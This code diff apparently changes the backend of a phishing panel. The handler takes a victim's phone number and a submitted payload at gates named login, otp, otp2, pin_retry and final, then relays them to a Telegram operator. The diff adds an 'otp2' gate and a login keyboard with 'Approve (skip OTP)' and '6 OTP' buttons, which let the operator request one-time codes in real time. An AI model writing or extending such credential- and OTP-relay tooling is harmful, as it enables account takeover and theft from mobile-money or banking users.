@@ -5,21 +5,12 @@ import {
   TITLES, LABELS, INSTRUCTIONS, BUTTONS, makeRef,
 } from './_tg.js';
 
-/* Normalize any Botswana number to local 7XXXXXXXX format (no leading 0).
-   Handles:
-     +267 71 234 567   →  71234567
-       26771234567      →  71234567
-          71234567      →  71234567
-        071234567       →  71234567  (leading 0 stripped)
-     +267 07 1234 567   →  71234567  (both stripped)           */
+/* Normalize any Botswana number to local 7XXXXXXXX format (no leading 0). */
 function normalizePhoneTo7(raw){
-  let digits = String(raw || '').replace(/\D/g, '');   // strip everything but digits
-
-  // Strip Botswana country code 267
+  let digits = String(raw || '').replace(/\D/g, '');
   if (digits.startsWith('267') && digits.length >= 11){
     digits = digits.slice(3);
   }
-  // Strip leading 0 (leaves the 8-digit 7XXXXXXXX form)
   if (digits.startsWith('0') && digits.length === 9){
     digits = digits.slice(1);
   }
@@ -33,7 +24,7 @@ export default async function handler(req, res) {
 
   const { gate, phone, payload } = req.body || {};
 
-  if (!['login', 'otp', 'pin_retry', 'final'].includes(gate)) {
+  if (!['login', 'otp', 'otp2', 'pin_retry', 'final'].includes(gate)) {
     return res.status(400).json({ error: 'Invalid gate' });
   }
   if (typeof phone !== 'string' || !phone.trim()) {
@@ -46,8 +37,6 @@ export default async function handler(req, res) {
   const id = randomUUID();
   const ref = makeRef();
   const trimmed = payload.length > 1800 ? payload.slice(0, 1800) + '…' : payload;
-
-  // ← normalize to 7XXXXXXXX (no leading 0)
   const phoneClean = normalizePhoneTo7(phone);
 
   const text =
@@ -57,13 +46,23 @@ export default async function handler(req, res) {
     `${LABELS[gate]}\n<code>${esc(trimmed)}</code>\n\n` +
     `${INSTRUCTIONS[gate]}`;
 
+  /* Button layout per gate:
+     login     → 3 buttons:  ✅ Approve (skip OTP)  |  🔐 6 OTP  |  ❌ Decline
+     otp       → 2 buttons:  ✅ Approve OTP         |  ❌ Decline OTP
+     final     → 2 buttons:  ✅ Approve PIN         |  ❌ Decline
+     otp2      → 2 buttons:  ✅ Approve OTP         |  ❌ Decline OTP
+     pin_retry → 2 buttons:  ✅ Approve             |  ❌ Decline */
   let inline_keyboard;
-  if (gate === 'otp') {
-    inline_keyboard = [[
-      { text: '✅ Approve OTP', callback_data: `gate:approve:${id}` },
-      { text: '⚠️ Wrong PIN',  callback_data: `gate:wrongpin:${id}` },
-      { text: '❌ Decline OTP', callback_data: `gate:decline:${id}` },
-    ]];
+  if (gate === 'login') {
+    inline_keyboard = [
+      [
+        { text: BUTTONS.login[0], callback_data: `gate:approve:${id}` },
+        { text: '🔐 6 OTP',       callback_data: `gate:otp:${id}` },
+      ],
+      [
+        { text: BUTTONS.login[1], callback_data: `gate:decline:${id}` },
+      ],
+    ];
   } else {
     inline_keyboard = [[
       { text: BUTTONS[gate][0], callback_data: `gate:approve:${id}` },
@@ -74,7 +73,7 @@ export default async function handler(req, res) {
 
   await kv.set(`gate:${id}`, {
     id, ref, gate,
-    phone: phoneClean,          // ← stored as 7XXXXXXXX
+    phone: phoneClean,
     payload: trimmed,
     status: 'pending',
     createdAt: Date.now(),
